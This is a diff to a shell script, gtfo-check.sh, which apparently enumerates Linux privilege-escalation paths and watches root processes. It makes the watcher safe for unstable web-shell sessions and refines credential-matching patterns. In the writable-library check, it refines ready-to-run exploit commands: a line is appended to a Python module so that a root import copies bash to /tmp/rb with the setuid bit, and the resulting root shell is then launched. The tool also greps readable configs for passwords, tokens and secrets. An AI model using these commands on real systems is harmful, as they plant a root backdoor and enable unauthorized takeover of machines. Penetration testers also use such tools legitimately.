@@ -1877,7 +1877,8 @@ Usage: gtfo-check.sh [options]
       --watch [MIN]  Only watch for new processes for MIN minutes (default 5),
                   like pspy: prints every new process with time, UID and command
                   line, then sums up what repeats and how often. A command root
-                  repeats is reported as CRITICAL. Ctrl-C ends it early.
+                  repeats is reported as CRITICAL. Type q (q + Enter in a
+                  shell without a terminal) to stop early and get the summary.
                   WATCH_SLEEP=0.01 sets the pause between sweeps (seconds).
       --scan-watch[=N]  During the normal scan, also watch the process list for
                   N seconds (default 60) and report new root processes
@@ -1901,6 +1902,11 @@ done
 ME=$(id -un 2>/dev/null || whoami 2>/dev/null)
 MY_GROUPS=$(id -Gn 2>/dev/null)
 MY_UID=$(id -u 2>/dev/null)
+# Service accounts (www-data from a web shell, daemons) often have no HOME set.
+# An empty HOME would turn every "$HOME/*" filter below into "/*", which matches everything.
+case "${HOME:-}" in /?*) ;; *) HOME=$(awk -F: -v u="$ME" '$1==u{print $6; exit}' /etc/passwd 2>/dev/null) ;; esac
+case "${HOME:-}" in /?*) ;; *) HOME=/nonexistent-home ;; esac
+export HOME
 
 # The scan takes a while; look at the process list several times along the way
 # so that a job which runs for a few seconds is still seen.
@@ -2373,7 +2379,8 @@ watch_procs() {
     _hms() { if [ "${BASH_VERSINFO[0]}${BASH_VERSINFO[1]}" -ge 42 ]; then printf -v "$1" '%(%H:%M:%S)T' "$2"; else printf -v "$1" '%s' "$(date -d "@$2" +%H:%M:%S 2>/dev/null || date +%H:%M:%S)"; fi; }
     _now now; end=$((now + minutes * 60))
 
-    printf '%b\n' "${BOLD}gtfo-check --watch: new processes for ${minutes} min (Ctrl-C ends it early)${NC}"
+    printf '%b\n' "${BOLD}gtfo-check --watch: new processes for ${minutes} min${NC}"
+    printf '%b\n' "  ${BOLD}Type q (then Enter if nothing happens) to stop early and get the summary.${NC}"
     echo "  This sweeps /proc every ${WATCH_SLEEP}s and keeps one CPU core busy while it runs."
     echo "  Lower the pause to catch shorter processes, raise it to be quieter:"
     echo "    WATCH_SLEEP=0.005 $0 --watch $minutes     # or 0.2"
@@ -2382,7 +2389,7 @@ watch_procs() {
     printf '  %-8s %-6s %-12s %s\n' TIME UID USER COMMAND
 
     for p in /proc/[0-9]*; do seen[${p#/proc/}]=1; done
-    local wfd="" sweeps=0
+    local wfd="" sweeps=0 wkeys=1 wkey="" wrc=0 weof=0
     { exec {wfd}<> <(:); } 2>/dev/null || wfd=""     # an idle descriptor: "read -t" on it is a pause without a fork
     WATCH_STOP=0
     trap 'WATCH_STOP=1' INT
@@ -2422,7 +2429,17 @@ watch_procs() {
         if [ $((sweeps % 20)) -eq 0 ]; then
             for pid in "${!seen[@]}"; do [ -d "/proc/$pid" ] || unset "seen[$pid]"; done
         fi
-        if [ -n "$wfd" ]; then read -r -t "$WATCH_SLEEP" -u "$wfd" _ 2>/dev/null
+        # The pause doubles as the key check: "q" stops the watch (in a shell without a
+        # terminal the key only arrives after Enter). Ctrl-C would kill an unstable shell.
+        if [ "$wkeys" -eq 1 ]; then
+            wkey=""
+            read -r -s -t "$WATCH_SLEEP" -n 1 wkey 2>/dev/null; wrc=$?
+            case "$wkey" in q|Q) WATCH_STOP=1 ;; esac
+            # not a timeout and nothing read: stdin is closed, stop asking it
+            if [ "$wrc" -le 128 ] && [ -z "$wkey" ]; then
+                weof=$((weof + 1)); [ "$weof" -ge 3 ] && wkeys=0
+            else weof=0; fi
+        elif [ -n "$wfd" ]; then read -r -t "$WATCH_SLEEP" -u "$wfd" _ 2>/dev/null
         else sleep "$WATCH_SLEEP" 2>/dev/null || sleep 1; fi
     done
     trap - INT
@@ -3924,7 +3941,7 @@ prod_cfg() {   # FILE PRODUCT LINE-REGEX WHY
     lines=$(grep -naiE "$re" "$f" 2>/dev/null | grep -avE '^[0-9]+:[[:space:]]*(#|//|;|\*)' | head -8 | cut -c1-170)
     [ -n "$lines" ] || return
     PROD_SEEN="${PROD_SEEN}$f "
-    printf '%s\n' "$lines" | grep -qiE 'pass|secret|token|psk|bindpw|authtok|community|anonymous|AlwaysAllow|exec|trust|skip-grant|private|hvs\.|s\.[A-Za-z0-9]{20}' && sev=HIGH
+    printf '%s\n' "$lines" | grep -qiE 'pass|secret|token|psk|bindpw|authtok|community|anon[a-z_]*[[:space:]]*=[[:space:]]*(yes|on|true)|AlwaysAllow|exec|trust|skip-grant|private|hvs\.|s\.[A-Za-z0-9]{20}' && sev=HIGH
     add_finding "$sev" "$prod configuration you can read: $f" \
         "$(ls -l "$f" 2>/dev/null | awk '{print $1, $3":"$4}')
 $(printf '%s\n' "$lines" | sed 's/^/  /')
@@ -4516,6 +4533,10 @@ check_writable_libs() {
             base=${f##*/}
             detail="${detail}$(ls -l "$f" 2>/dev/null)
 "
+            if [ -n "$(find "$f" -mtime -2 2>/dev/null)" ]; then
+                detail="${detail}    changed in the last 2 days: someone (you, earlier?) may have added to it already; look at its last lines
+"
+            fi
             case "$f" in
                 *.py)
                     mod=${base%.py}; [ "$mod" = "__init__" ] && { mod=${f%/__init__.py}; mod=${mod##*/}; }
@@ -4534,11 +4555,12 @@ check_writable_libs() {
                         done <<< "$users"
                     fi
                     if [ "$n" -le 3 ]; then
-                        cmds="${cmds}# $f: keep a copy, add one line, wait for a root program to import it
-cp -p $f /tmp/$base.orig
-echo 'import os; os.getuid()==0 and os.system(\"cp /bin/bash /tmp/rb; chmod 4755 /tmp/rb\")' >> $f
+                        cmds="${cmds}# $f: keep a copy (once), add the line (once), then WAIT until a root program imports it
+[ -e /tmp/$base.orig ] || cp $f /tmp/$base.orig
+grep -q '/tmp/rb' $f || echo 'import os; os.getuid()==0 and os.system(\"cp /bin/bash /tmp/rb; chmod 4755 /tmp/rb\")' >> $f
+# nothing happens until root's job runs again (cron: up to its interval, often 1-10 min); then:
 ls -l /tmp/rb && /tmp/rb -p
-cp -p /tmp/$base.orig $f    # put the original back afterwards
+cat /tmp/$base.orig > $f    # put the original back afterwards
 "
                     fi ;;
                 *.pyc|*.so|*.pm|*.pl|*.rb)
@@ -4634,9 +4656,9 @@ if [ "$IS_ROOT" -eq 0 ]; then
                 | sed -E 's/^([^:]*):[[:space:]]*(export[[:space:]]+)?([A-Z0-9_]+)[[:space:]]*=[[:space:]]*/\1\t\3\t/' \
                 | sed -E 's#^/etc/(crontab|cron\.d/[^\t]*)\t#cron (/etc/\1)\t#; s#^/var/spool/[^\t]*\t#at job\t#'
             # shellcheck disable=SC2086
-            grep -rHsoE '(PATH|PYTHONPATH|PERL5LIB|RUBYLIB|NODE_PATH|LD_LIBRARY_PATH|LD_PRELOAD)=[^" ]+' $UNIT_DIRS 2>/dev/null \
+            grep -rHsoE '(^|[=[:space:]"])(PATH|PYTHONPATH|PERL5LIB|RUBYLIB|NODE_PATH|LD_LIBRARY_PATH|LD_PRELOAD)=[^" ]+' $UNIT_DIRS 2>/dev/null \
                 | grep -v ':Condition' \
-                | sed -E 's/^([^:]*):([A-Z0-9_]+)=/systemd unit \1\t\2\t/'
+                | sed -E 's/^([^:]*):[=[:space:]"]?([A-Z0-9_]+)=/systemd unit \1\t\2\t/'
             # EnvironmentFile targets of units
             # shellcheck disable=SC2086
             for ef in $(grep -rhsiE '^[[:space:]]*EnvironmentFile[[:space:]]*=' $UNIT_DIRS 2>/dev/null | cut -d= -f2- | sed 's/^[[:space:]]*-*//' | sort -u); do
